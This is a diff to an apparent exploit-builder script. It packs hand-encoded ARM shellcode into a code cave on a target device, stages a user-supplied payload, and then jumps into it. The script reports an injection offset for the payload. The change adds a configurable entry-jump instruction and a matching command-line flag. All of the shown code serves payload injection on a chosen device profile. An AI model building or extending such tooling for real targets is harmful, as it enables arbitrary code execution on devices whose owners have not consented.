@@ -43,7 +43,15 @@ SAVE_IP = CAVE + 0x900
 def p32(x): return struct.pack("<I", x & 0xffffffff)
 def words(*xs): return b"".join(p32(x) for x in xs)
 
-def build(profile, payload):
+def stage_entry_jump(delta):
+    if delta == 0:
+        return 0xE1A0F004  # mov pc, r4
+    if not 0 < delta <= 255:
+        raise ValueError("stage entry delta must be between 1 and 255 bytes")
+    return 0xE284F000 | delta  # add pc, r4, #delta
+
+
+def build(profile, payload, stage_entry_delta=0):
     p = PROFILES[profile]
     copy_len = FULL - DEST + len(payload)
     copy_len = (copy_len + 3) & ~3
@@ -92,7 +100,7 @@ def build(profile, payload):
         0xE1A01005,        # mov r1,r5
         0xE59F3004,        # ldr r3,[pc,#4] -> literal at +20
         0xE12FFF33,        # blx r3
-        0xE1A0F004,        # mov pc,r4
+        stage_entry_jump(stage_entry_delta),
         p["coherent"],
     )
 
@@ -119,9 +127,11 @@ def main():
     ap.add_argument("--profile",choices=PROFILES,required=True)
     ap.add_argument("--payload",required=True)
     ap.add_argument("--out",required=True)
+    ap.add_argument("--stage-entry-delta", type=int, default=0,
+                    help="advance the post-flush jump by N bytes (default 0 keeps mov pc,r4)")
     a=ap.parse_args()
     payload=open(a.payload,"rb").read()
-    out=build(a.profile,payload)
+    out=build(a.profile,payload,a.stage_entry_delta)
     open(a.out,"wb").write(out)
     print(f"wrote {a.out}: {len(out)} bytes; inject at payload offset 1420")
     p = PROFILES[a.profile]
